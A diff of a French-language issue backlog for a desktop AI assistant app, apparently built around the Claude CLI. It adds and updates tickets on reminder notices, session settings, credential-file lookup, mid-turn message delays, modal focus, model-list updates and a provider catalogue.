+**Non vérifié en réel** : aucun tour Claude réel (le sidecar en cours n'a pas l'outil tant qu'il n'est pas relancé). La page Chat n'a pas l'outil : chat pur sans outils, hors périmètre.
 
 ### T-230 — Pièces jointes dans la réponse du veilleur
 
@@ -192,11 +682,13 @@ au backlog, jamais l'inverse (voir `docs/github.md` §5).
 
 ### T-226 — Réveil annulé : la notice du haut reste affichée
 
-**Type** bug · **Prio** P3 · **Statut** ouvert · **Créé** 2026-11-19
+**Type** bug · **Prio** P3 · **Statut** en cours · **Créé** 2026-11-19
 
 **Constat** (2026-11-19, capture de David, page Projets) : un réveil armé par l'agent (T-219) puis désactivé dans ⏰ laisse la notice « Réveil armé par l'agent — 23:35 (annulable dans ⏰) » au-dessus du fil de l'onglet. Elle annonce un réveil qui n'existe plus.
 
 **Piste** : `reveilNotice` du runtime de conversation est posé à l'armement (`ui/src/reveilAgent.ts`) et au déclenchement (`ui/src/useReveil.ts`), mais rien ne l'efface quand le réveil est annulé ou retiré : l'annulation dans ⏰ (`ReveilControl.tsx`) ne touche que `reveils`. À l'annulation, effacer la notice si elle porte sur ce réveil (ou la remplacer par « Réveil annulé »). Vérifier aussi le même cas côté page Chat.
+
+**Correction (2026-12-22)** : la notice porte l'id du réveil annoncé ; `gererReveils`, commun aux pages Projets et Chat, l'efface quand ce réveil est supprimé ou modifié. Tests ajoutés. **Reste** : validation à l'écran.
 
 ### T-225 — Déverrouiller automatiquement le coffre sur un poste hors domaine
 
@@ -284,11 +776,13 @@ au backlog, jamais l'inverse (voir `docs/github.md` §5).
 
 ### T-223 — Fin de tour : fournisseur, modèle et agent recopiés depuis l'état d'affichage
 
-**Type** bug · **Prio** P3 · **Statut** ouvert · **Créé** 2026-11-19
+**Type** bug · **Prio** P3 · **Statut** en cours · **Créé** 2026-11-19
 
 **Constat** (relevé pendant T-189, consigné le 2026-11-19) : la sauvegarde de fin de tour recopie encore `providerId`, `model` et `selectedAgent` depuis l'état d'affichage vers la session ACTIVE (`buildLiveSessions` d'AgentPage et de ChatPage). Si l'utilisateur a changé d'onglet ou de réglage pendant le tour, la session peut recevoir des valeurs qui ne sont pas les siennes. Même défaut de fermeture périmée que celui corrigé pour le compte dans T-189 (`avecCompteMoteur` / `avecCompteChat`), antérieur à T-189.
 
 **Piste** : poser ces champs SUR la session au geste de l'utilisateur, comme pour le compte, et ne plus les recopier à la sauvegarde.
+
+**Correction (2026-12-22)** : `useConfigAffichee.ts` : les réglages affichés et l'id de leur conversation sont lus ensemble, depuis le dernier rendu ; `buildLiveSessions` (pages Projets et Chat) ne les recopie que sur cette conversation. La piste « poser au geste » n'a pas été suivie : elle touchait une vingtaine de points d'appel. **Reste** : changer d'onglet pendant un tour réel.
 
 ### T-220 — Jeton d'API posé dans un `.env` de projet : le coffre MCP est introuvable pour un agent
 
@@ -337,7 +831,7 @@ au backlog, jamais l'inverse (voir `docs/github.md` §5).
 
 ### T-218 — Session neuve sur un relais Remote Control impossible : `organizationUuid` introuvable dans `.credentials.json`
 
-**Type** bug · **Prio** P1 · **Statut** ouvert · **Créé** 2026-11-18
+**Type** bug · **Prio** P1 · **Statut** en cours · **Créé** 2026-11-18
 
 **Constat** (2026-11-18) : ouvrir une session neuve sur un relais Remote Control (`ouvrirFil` → `creerSurRelais` → `poster`, `sidecar/src/filsSessionsDistantes.ts`) échoue à chaque essai avec le message « Aucun « organizationUuid » dans `~/.claude/.credentials.json` : reconnectez Claude Code à claude.ai (/login). ». Se reconnecter ne change rien.
 
@@ -346,6 +840,8 @@ au backlog, jamais l'inverse (voir `docs/github.md` §5).
 **Correction attendue** : lire `oauthAccount.organizationUuid` dans le `.claude.json` du compte, en tenant compte de `CLAUDE_CONFIG_DIR` (compatible avec le compte Teams) ; garder l'ancien emplacement en repli ; un test. Les sessions interactives et la liste ne sont pas touchées (aucun POST).
 
 **Liens** : bloque la validation en réel de T-180 ; concerne le compte Teams de T-189.
+
+**Correction (2026-12-22)** : cause confirmée sur le fichier réel (`.credentials.json` n'a pas le champ, `~/.claude.json` le porte sous `oauthAccount`). `lireOrganisation` lit le `.claude.json` du compte (`$CLAUDE_CONFIG_DIR`, sinon dossier personnel), avec l'ancien emplacement en repli. Test ajouté. **Reste** : ouvrir une session neuve sur un relais réel.
 
 ### T-217 — CI Windows : garde-fou de source en `\n` sur un fichier extrait en CRLF
 
@@ -4663,10 +5159,166 @@ dépassé ; succès ⇒ cadence nominale). **98 tests Rust au vert, code de sort
 
 [gpu_probe.rs](../src-tauri/src/gpu_probe.rs) · [system_probe.rs](../src-tauri/src/system_probe.rs) · [App.tsx](../ui/src/App.tsx) · [systemClient.ts](../ui/src/systemClient.ts) · [protocol.md](protocol.md)
 
+### T-259 — Message envoyé pendant un tour : invisible jusqu'au prochain retour d'outil, sans réponse
+
+**Type** bug · **Prio** P2 · **Statut** ouvert · **Créé** 2026-12-21
+
+**Constat** (2026-12-21, page Projets, projet privé de l'utilisateur, moteur Claude Perso, modèle claude-opus-5-5, signalé par l'utilisateur : « je demande ce qu'il fait, pas de réponse, c'est ennuyeux »). Relevé dans le journal de session du CLI (entrées `queue-operation`, heures UTC) :
+- 12 h 54 min 17 s, « tout est copié ? », puis 12 h 58 min 46 s, « tu fais quoi ? » : tous deux absorbés (`reason: absorbed_mid_turn`) à 13 h 03 min 49 s, soit 9 min et 5 min d'attente ;
+- 13 h 05 min 32 s, « tu veux bien dire que ce que tu fais ? » : absorbé à 13 h 13 min 29 s, soit 8 min. Pendant ce temps, le tour était bloqué dans un seul appel `mcp__iaction__relais_demander` (destinataire un poste distant), parti à 13 h 04 min 11 s et revenu à 13 h 13 min 29 s : 9 min 18 s d'attente de la réponse du poste, sans retour d'outil intermédiaire, donc sans point d'injection pour le message poussé ;
+- le matin même, « quel taille pour le reptoire audio ? » envoyé à 12 h 09 min 32 s, absorbé à 12 h 13 min 31 s (4 min).
+- À l'injection de 13 h 13 min 29 s (le CLI encadre le message de « The user sent a new message while you were working »), l'agent n'a produit AUCUN bloc texte : seulement un bloc de réflexion (« Je vérifie la copie sur la clé, la conversion des audios étant terminée… ») puis trois appels Bash enchaînés, dont le dernier avec un timeout de 600 s (conversion ffmpeg). La question « tu fais quoi ? » n'a donc jamais reçu de réponse visible.
+
+**Mécanisme** (d'après le code, non éprouvé à l'exécution) : `sidecar/src/claudeTurnPrompt.ts` (`push()`) glisse le message dans l'entrée du tour en cours ; le CLI ne l'injecte qu'au prochain retour d'outil (comportement documenté en tête de fichier, mesuré à T+12 s sur un Bash court). Un outil long (`relais_demander` en attente de la réponse, Bash avec timeout de 10 min, attente de tâches de fond) repousse d'autant la prise en compte. Côté interface, la bulle affiche « message parti » ; T-087 (`push_perdu`) ne couvre que le cas où le tour se clôt sans retour d'outil. Rien n'indique que le message attend un retour d'outil, ni depuis combien de temps.
+
+**Pistes** (non arbitrées, rien de tranché ici) : (1) dans la bulle du message poussé, état « en attente d'un retour d'outil depuis N s » tant que le CLI n'a pas confirmé l'absorption, avec un bouton « interrompre pour poser la question » ; (2) dans `relais_demander`, ne pas bloquer le tour pendant l'attente de la réponse du poste : déposer, rendre la main, la réponse revient par notification comme une tâche de fond ; (3) consigne du moteur Claude Perso : à un message reçu en cours de tour, répondre d'abord par un bloc texte d'une ligne, avant tout nouvel appel d'outil.
+
+**Liens** : T-087 (push_perdu), T-064 (pièces poussées), T-241 (accusé de réception du veilleur), T-249 (demande non relevée pendant 31 min).
+
+### T-260 — Fenêtre de saisie d'un secret : le curseur n'est pas dans le champ du mot de passe
+
+**Type** feat · **Prio** P3 · **Statut** en cours · **Créé** 2026-12-21
+
+**Demande** (2026-12-21, David, verbatim) : « mettre le curseur sur le texte de mot de passe à remplir quand on ouvre le secret ». Constat d'ergonomie : à l'ouverture de la fenêtre de saisie, le curseur n'est pas dans le champ du mot de passe ; il faut cliquer dedans avant de taper. Cause non comprise à ce stade.
+
+**Fichiers concernés** (lecture seule, aucun code modifié) :
+- [CoffreControle.tsx](../ui/src/CoffreControle.tsx) : `Ouverture`, champ `#coffre-saisie` (l. 241-243) déjà muni de `autoFocus` ; `Creation`, champ `#coffre-mdp` (l. 364-366) également muni de `autoFocus` ; `CoffreModale` (l. 147) qui enveloppe la fenêtre.
+- [Modal.tsx](../ui/src/Modal.tsx) : le `<dialog>` est ouvert par `showModal()` dans un `useEffect` exécuté après le montage des enfants.
+- [SecretsCoffre.tsx](../ui/src/SecretsCoffre.tsx) : `MotDePasse` (champs `#coffre-ancien`, l. 227, sans `autoFocus`). La recherche `type="password"` n'a pas trouvé de champ de valeur de secret ailleurs dans `ui/src` ; la fenêtre visée est probablement celle d'ouverture du coffre (`CoffreControle.tsx`), à confirmer avec David.
+
+**Hypothèse non vérifiée** : `autoFocus` est appliqué au montage du champ, alors que le `<dialog>` n'est pas encore ouvert (`showModal()` ne vient qu'ensuite dans `Modal.tsx`). Un focus posé sur un élément hors dialogue ouvert pourrait être perdu. À vérifier dans l'application avant de conclure.
+
+**Piste** (non implémentée) : focus explicite sur le champ après l'ouverture de la modale (ref sur l'input, `focus()` dans l'effet qui appelle `showModal()`), plutôt que le seul `autoFocus`.
+
+**Critère de succès** : à l'ouverture de la fenêtre de saisie d'un secret, la frappe va directement dans le champ du mot de passe, sans clic.
+
+**Liens** : T-221 (coffre de secrets chiffré), T-225 (déverrouillage automatique du coffre).
+
+**Correction (2026-12-22)** : `Modal.tsx` ne monte son contenu qu'une fois le `<dialog>` ouvert, donc `autoFocus` agit sur un champ affichable. Vaut pour toutes les modales. **Reste** : constater dans l'application que la frappe va dans le champ.
+
+### T-261 — Vue zen sous Windows : la partie haute reste affichée, au-delà de 6 conversations la zone de conversation se réduit à peu de chose
+
+**Type** feat · **Prio** P2 · **Statut** ouvert · **Créé** 2026-12-21
+
+**Demande** (2026-12-21, David, verbatim) : « pour windows, la vue zen devrait couvrir aussi la partie du haut, après plus de 6 conversations on ne voit plus grand chose ».
+
+**Interprétation à confirmer avec David** : la « vue zen » du code est le repli des deux panneaux latéraux (Ctrl+L, `basculerTousPanneaux`). Il n'existe pas de mode « zen » distinct dans `ui/src` : le mot n'apparaît que dans des commentaires. Le repli masque les barres latérales et laisse affichée la partie haute de la fenêtre.
+
+**Ce que la vue zen masque aujourd'hui** (lecture du 2026-12-21, rien modifié) :
+- les deux barres latérales (`<aside class="agent-sidebar">`) : `PanneauLateral` ne rend l'`aside` que si `usePanneauVisible(cote)` est vrai (`ui/src/SidebarSection.tsx`). État partagé et bascule dans `ui/src/panneauxLateraux.ts` (`basculerTousPanneaux`) ; raccourci dans `ui/src/App.tsx` (gestionnaire `keydown`, touche « l », sans Maj).
+- les poignées `panneau-poignee` restent montées, pour rouvrir un panneau à la souris.
+
+**Ce que la vue zen laisse affiché** :
+- l'en-tête global : fonction `Header` de `ui/src/App.tsx` (rendue dans `div.app-shell`) avec le bloc « IA STUDIO » et sa version, les widgets contexte, système, usage, veilleur et coffre, puis la barre de navigation `app-nav` (`ui/src/barreNavigation.tsx`). Son CSS (`.app-header`, `.app-header__top`, `.app-nav` dans `ui/src/App.css`) ne dépend pas de l'état des panneaux ;
+- les bandeaux `SidecarMortBanner` et `BandeauCoquilleMuette`, rendus sous l'en-tête (`ui/src/App.tsx`) ;
+- la barre d'onglets de conversations `BarreOnglets` (`ui/src/BarreOnglets.tsx`, classe `.agent-tabs`), rendue dans la colonne principale de `ui/src/AgentPage.tsx` (vers l. 2431) et `ui/src/ChatPage.tsx` (vers l. 2308). Son CSS (`.agent-tabs`, `ui/src/App.css` vers l. 4879) est en `flex-wrap: wrap` : avec beaucoup d'onglets, elle passe sur plusieurs lignes au lieu de défiler. Non mesuré à l'écran ;
+- les bandeaux `agent-tabs__notice` (débord, réveil, coffre vidé…), empilés sous la barre d'onglets (`ui/src/ChatPage.tsx` vers l. 2322-2355, `ui/src/agentPageEcrans.tsx` vers l. 82-109).
+
+**Comportement propre à Windows** : aucun trouvé dans `ui/src` pour la mise en page (pas de branche sur la plateforme). Côté Rust, la fenêtre est créée sans `decorations` : `src-tauri/tauri.conf.json` (bloc `app.windows`, vers l. 13) et `src-tauri/src/fenetres.rs` (`ouvrir_fenetre`, vers l. 144). La barre de titre est donc celle par défaut de Tauri, dessinée hors de la webview et non pilotée par le CSS : Ctrl+L ne la masque pas. Le `#[cfg(target_os = "windows")]` de `src-tauri/src/open_external.rs` ne concerne pas la mise en page. Hauteur réelle de la barre de titre et de la barre d'onglets à 6 conversations et plus : non mesurée, à relever sur le poste Windows.
+
+**Point à vérifier avant de coder** : le ticket T-154 (Ctrl+L sans effet sous Windows) établit que la version 0.5.0 installée sous Windows ne repliait pas les panneaux, et que le repli était attendu dans une version suivante. Vérifier la version installée sur le poste avant de conclure que la vue zen y est présente.
+
+**Piste** (non implémentée, rien d'arbitré ici) : en vue zen, replier aussi la partie haute : barre d'onglets sur une seule ligne défilante au lieu de `flex-wrap`, ou onglets repliés ; en-tête `app-header` masqué, réaffiché au survol du bord supérieur ou par un raccourci. Garder le même raccourci Ctrl+L pour replier l'ensemble, plutôt qu'un second raccourci.
+
+**Critère de succès** : sur Windows, en vue zen avec 10 conversations ouvertes, la zone de conversation occupe l'essentiel de la fenêtre, et la partie haute réapparaît à la demande. À vérifier sur le poste Windows.
+
+**Liens** : T-154 (Ctrl+L sans effet sous Windows, en cours), T-161 (doublon de T-154, abandonné).
+
+### T-266 — Une nouvelle conversation reprend le modèle de la conversation affichée
+
+**Type** bug · **Prio** P2 · **Statut** en cours · **Créé** 2026-12-22
+
+**Constat** (2026-12-22, David, verbatim) : « pourquoi les nouvelle conversation n'arrive pas en 5.6 ? ». Le défaut enregistré est pourtant bon (`opus` → `claude-opus-5-6`).
+
+**Cause** : les deux sites de création d'`AgentPage.tsx` passaient à `moteurNouvelleSession` le modèle affiché. Depuis un fil resté en Opus 5.5, la nouvelle conversation naissait en 5.5 ; le réglage « Modèle par défaut (Projets) » n'était pas lu.
+
+**Correction** : sur l'abonnement Claude, `moteurNouvelleSession` (`ui/src/modeleProjet.ts`) prend le modèle par défaut, et le sélecteur suit. Un moteur neutre garde son modèle. Tests ajoutés.
+
+**Limite** : une conversation vide déjà ouverte est réutilisée telle quelle, avec son modèle.
+
+**Reste** : valider dans l'application.
+
+### T-263 — Opus 5.6 absent de la liste : le CLI embarqué 0.3.322 ne le connaissait pas
+
+**Type** tech · **Prio** P3 · **Statut** fait · **Créé** 2026-12-22 · **Clos** 2026-12-22
+
+**Constat** (2026-12-22, demande utilisateur) : `node scripts/veille-modeles.mjs --sans-notif` signale « NOUVEAU — claude-opus-5-6 (SDK publié 0.3.354, installé 0.3.322) ».
+
+**Correction** (même pratique que T-143 et T-212) :
+- `sidecar/package.json` : `^0.3.322` → `^0.3.354`, `npm install` joué depuis la racine.
+- `claude-opus-5-6` remplace `claude-opus-5-5` dans `ui/src/modelesAbonnementClaude.ts` et sa copie `sidecar/src/changerModele.ts` : même tarif ($4 / $20 par Mtok), même fenêtre de 1 M, cinq niveaux d'effort. `claude-opus-5-5` rejoint `MODELES_HERITES_CLAUDE` : un fil épinglé dessus continue de tourner et garde son réglage d'effort.
+- Défauts passés à `claude-opus-5-6` : paliers `moyen` et `complexe` (sidecar `router.ts` + miroir `ui/src/routerAdmin.ts`), `MODELE_DEFAUT_USINE`, formulaire du veilleur. Les réglages déjà enregistrés ne sont PAS réécrits.
+
+**Vérification** : appel réel par le CLI embarqué (`--model claude-opus-5-6`) réussi, fenêtre rapportée 1 000 000, sortie 128 000.
+
+### T-265 — Mise à jour des modèles Claude trop compliquée
+
+**Type** feat · **Prio** P2 · **Statut** en cours · **Créé** 2026-12-22
+
+**Demande** (2026-12-22, David, verbatim) : « check le veilleur la mise a jour des llm n'st pas assez simple ».
+
+**Constat** : adopter Opus 5.6 (T-263) a demandé une douzaine de fichiers à la main. Le veilleur du relais, lui, enregistre un identifiant complet : il reste sur l'ancien modèle tant que personne ne rouvre sa configuration (constaté : `claude-opus-5-5` après le passage à Opus 5.6).
+
+**Fait** (2026-12-22) :
+- `npm run modeles:maj` (`scripts/maj-modeles.mjs`) : détecte les nouveautés, monte l'agent SDK, fait un appel réel par modèle, remplace le modèle courant partout et garde l'ancien parmi les hérités. S'arrête avant toute écriture dans la liste si un modèle ne répond pas. La notification de la veille donne la commande. Première utilisation : `claude-sonnet-5-5` → `claude-sonnet-5-6`.
+- Veilleur : le champ Modèle propose « Opus — toujours le dernier » (de même pour chaque famille). La valeur enregistrée est `opus`, traduite au moment du tour (`modeleCourant`, `sidecar/src/changerModele.ts`). C'est le défaut d'un nouveau veilleur. Un identifiant complet reste possible et fige le modèle.
+- Modèle par défaut des Projets (Configuration) : même choix « toujours le dernier », et c'est le réglage d'usine (`opus`). Avant, choisir un modèle enregistrait son identifiant complet, qui serait resté en arrière à la sortie suivante.
+
+**Reste** : les veilleurs déjà enregistrés gardent leur identifiant (la config est scellée par l'approbation) : choisir « toujours le dernier » et ré-enregistrer une fois, sur chaque poste. Valider dans l'application.
+
+### T-264 — Veille des modèles aveugle depuis le SDK 0.3.354
+
+**Type** bug · **Prio** P2 · **Statut** fait · **Créé** 2026-12-22 · **Clos** 2026-12-22
+
+**Constat** (2026-12-22) : avec le SDK 0.3.354, `node scripts/veille-modeles.mjs --sans-notif` répond « RAS […] liste à jour » alors que le binaire contient `claude-sonnet-5-6`, plus récent que le `claude-sonnet-5-5` de la liste.
+
+**Cause** : dans ce binaire, des chaînes voisines sont collées sans séparateur (`claude-sonnet-5-6original`, `claude-haiku-5-5us`, `claude-sonnet-4-5claude-opus-5-6claude-opus-4-8`). La garde `(?![\w-])` de `RE_ID_BINAIRE` (`scripts/veille-modeles.mjs`) écarte tout id suivi d'une lettre.
+
+**Piste** : accepter un id suivi d'une lettre, en continuant d'écarter les ids datés et tronqués ; ajouter ces trois formes au test.
+
+**Correction (2026-12-22)** : la garde de `RE_ID_BINAIRE` n'écarte plus qu'un chiffre, un tiret ou un souligné ; une lettre collée est admise. Test ajouté avec les formes relevées. Vérifié sur le binaire 0.3.354 : la veille signale désormais `claude-sonnet-5-6`.
+
+### T-262 — Le fournisseur Swiftask enregistré n'a jamais reçu le profil R8 (catalogue complet) : le sélecteur ne montre que la liste courte de `/v1/models` (20 slugs, 3 Mistral) au lieu des 109 modèles de conversation du catalogue public
+
+**Type** bug · **Prio** P2 · **Statut** en cours · **Créé** 2026-12-21
+
+**Constat** (2026-12-21, signalé par David : « mistral n'est pas à jour, il y en a plus dans l'interface Swiftask »). Le sélecteur de la page Projets (moteur Swiftask) n'affichait que `mistral-large-2512`, `mistral-medium-3-5` et `scaleway-mistral-small-3-2-24b-instruct`. Mesures du 2026-12-21, sans clé :
+- `GET https://graphql.swiftask.ai/v1/models` : 20 slugs, dont exactement ces trois Mistral ;
+- `GET https://graphql.swiftask.ai/public/bots` : 117 entrées, dont 109 `isChatLMM`, dont 12 Mistral (`mistral-large-4`, `mistral-medium-3-1`, `magistral-medium-latest`, `mistral-glm-5.4`…).
+
+**Cause probable, non confirmée dans l'application** : l'entrée `providers[]` d'id `swiftask` de `~/.config/net.duvam.iaction/config.json` n'a pas de clé `traits`, ni dans le fichier courant ni dans aucune sauvegarde depuis le 2026-08-12. Le profil `PROFILS_CONNUS` (`ui/src/providerTraits.ts`, `catalogUrl` / `catalogShape` « slugs ») ne fait que pré-remplir le formulaire `ui/src/ProviderForm.tsx` à la création. Un fournisseur créé avant R8, ou sans choisir le préréglage, ne le reçoit jamais, et rien ne le signale.
+
+**Recherche de migration** (lecture seule, 2026-12-21) : aucune migration trouvée. `src-tauri/src/config_store.rs` lit et écrit le JSON brut sans normaliser `providers[]`. `ui/src/providerAdmin.ts` (l. 84-86 et 147) recopie `traits` tel quel depuis la config. `sidecar/src/profilFournisseur.ts` (l. 117-137) ne normalise que le `traits` reçu par `providers.set`. `docs/spec-r8-profils-fournisseur.md` (l. 246-249) prévoit l'application du préréglage Swiftask à la main sur le fournisseur existant, sans automatisme.
+
+**Contournement** (2026-12-21, à la main) : ajout de `traits` identiques au préréglage dans `config.json`, sauvegarde `config.json.avant-traits-swiftask-20261221`. Effet attendu au prochain démarrage d'IAction (table des fournisseurs poussée au sidecar) : non vérifié dans l'application.
+
+**Risque** : un enregistrement du formulaire Fournisseurs depuis un état en mémoire sans `traits` pourrait les effacer. Non testé.
+
+**Pistes** (non arbitrées) : (1) migration au chargement qui complète les traits d'un fournisseur dont la `baseUrl` correspond à un profil connu et qui n'en a pas ; (2) avertissement dans la page Fournisseurs « profil connu non appliqué ».
+
+**Critère de succès** : après redémarrage sans manipulation à la main, le sélecteur Swiftask affiche les modèles de conversation du catalogue public, et un fournisseur créé avant R8 reçoit son profil sans geste de l'utilisateur.
+
+**Liens** : T-021 (catalogue Swiftask, clos le 2026-08-11 par R8-A), lien de contexte : [spec-r8-profils-fournisseur.md](spec-r8-profils-fournisseur.md).
+
+**Correction (2026-12-22)** : piste 1. Au premier démarrage, un fournisseur sans `traits` à l'adresse d'un profil connu reçoit ce profil, écrit dans la config (`profilsFournisseursCompletes` évite de le refaire). Le risque noté plus haut était réel : le formulaire effaçait `billing`, `coutRemonte` et `creditsPath` à chaque enregistrement ; ils sont maintenant conservés. Tests ajoutés. **Reste** : vérifier le sélecteur Swiftask après redémarrage.
+
 ## Archivés
 
 | ID    | Type | Prio | Statut    | Titre |
 |-------|------|------|-----------|-------|
+| T-246 | bug  | P3   | fait      | « You've hit your limit » (libellé du CLI) n'était pas classé « abonnement » par `classerErreurClaude` : ni conseil adapté, ni détection de quota |
+| T-235 | bug  | P2   | fait      | Moteur neutre (« Swiftask ») : aucun outil de question exposé, l'agent appelle un outil inconnu (`C_…__clarify_question__…`, ✗) puis écrit qu'il posera ses arbitrages en texte ; la consigne de palette annonce `mcp__studio__ask_user` que ce moteur ne fournit pas |
+| T-236 | bug  | P2   | fait      | Moteur neutre (« Swiftask ») : une coupure du flux en cours d'étape (« erreur réseau: terminated ») termine tout le tour en erreur, sans nouvelle tentative, après des dizaines d'étapes réussies |
+| T-239 | bug  | P2   | fait      | Tâches de fond toujours illisibles malgré T-233 : l'encart de la barre droite et la note « en attente des rapports… » montrent encore la commande brute du `Bash` détaché (`while systemctl --user is-active -q …`), avec le correctif bien chargé |
+| T-252 | bug  | P2   | fait      | Fonds merveilles : presque que des parcs et des monuments ; les requêtes de peintures échouent (délai Wikidata, 429), et le tirage suit le nombre de fiches |
+| T-240 | bug  | P2   | fait      | Fonds merveilles : La Nuit étoilée ne s'affiche jamais (fichier Commons trop gros pour être réduit, erreur 422) et aucune couleur n'est extraite (80 échecs « miniature absente » : les miniatures viennent désormais de `thumb.wikimedia.org`, hôte non autorisé) |
+| T-241 | feat | P2   | fait      | Veilleur du relais : aucun accusé de réception — l'émetteur ne sait pas si sa demande a été relevée, si un tour tourne ou si elle dort dans la boîte ; il attend à l'aveugle |
+| T-243 | bug  | P1   | fait      | Veilleur du relais : demandes traitées dans l'ordre de la liste du relais (noms aléatoires), pas dans l'ordre d'arrivée |
+| T-245 | bug  | P1   | fait      | Connaissances : un lien vers un DOSSIER dans `.iaction/connaissances/` n'était pas suivi — l'index construit au démarrage perdait ces documents et écrasait un index plus complet |
+| T-238 | bug  | P3   | fait      | App de dev cassée en cours d'implémentation : import branché avant son module (règle « ajouter d'abord, brancher en dernier » inscrite dans l'agent `implementeur`) |
+| T-242 | feat | P1   | fait      | Veilleur du relais : config modifiable par l'agent (outil `veilleur_configurer`), un clic de l'utilisateur pour les réglages sensibles |
+| T-232 | feat | P1   | fait      | Historique consultable du veilleur (`historique.jsonl`, outil `veilleur_historique`) : retrouver une demande et suivre un tour, session connue dès l'`init` |
+| T-231 | feat | P2   | fait      | L'agent ferme lui-même sa conversation quand on le lui demande (outil `fermer_conversation`) |
 | T-230 | feat | P1   | fait      | Renvoyer des fichiers dans la réponse du veilleur, pour se passer de l'ancien outil séparé : dossier de sortie par demande, collecte contrôlée, pièces déposées avant le message |
 | T-228 | bug  | P3   | fait      | Le canal de journal `reveil` manquait à la liste de lecture de l'interface : ses entrées apparaissaient comme `sidecar` dans la page Système, et le filtre ne le proposait pas |
 | T-225 | feat | P2   | fait      | Déverrouiller automatiquement le coffre sur ce poste : clé du coffre au trousseau du système, permis seulement hors domaine — le poste du bureau reste au mot de passe |
@@ -4728,6 +5380,8 @@ dépassé ; succès ⇒ cadence nominale). **98 tests Rust au vert, code de sort
 | T-140 | bug  | P1   | fait      | Utilisation hebdomadaire d'abonnement : le regroupement par `resetsAt` brut fabrique une barre par relevé |
 | T-141 | bug  | P2   | fait      | Fenêtre de contexte : un palier unique de 200 k pour tous les modèles de l'abonnement, alors que seul Haiku l'est encore |
 | T-142 | tech | P3   | fait      | Fable 5.1 : le modèle existait au catalogue depuis un moment, mais le CLI embarqué ne le connaissait pas |
+| T-264 | bug  | P2   | fait      | Veille des modèles aveugle depuis le SDK 0.3.354 : le binaire colle les chaînes entre elles, `claude-sonnet-5-6` y est et n'est pas signalé |
+| T-263 | tech | P3   | fait      | Opus 5.6 absent de la liste : le CLI embarqué 0.3.322 ne le connaissait pas |
 | T-143 | tech | P2   | fait      | Opus 5.5 sorti le 2026-09-22, absent de la liste quatre jours plus tard — la liste en dur vieillit en silence, il faut une veille automatique |
 | T-144 | bug  | P1   | fait      | Une capture jointe de 2464 px empoisonne la session dès que l'historique dépasse 20 images : l'API la refuse à chaque tour, sans issue affichée |
 | T-145 | bug  | P2   | fait      | Modale « Question de l'agent » : le `context` joint (un tableau de 14 lignes) est tronqué et illisible — 640 px, préformaté sans retour à la ligne, ascenseur dans l'ascenseur |
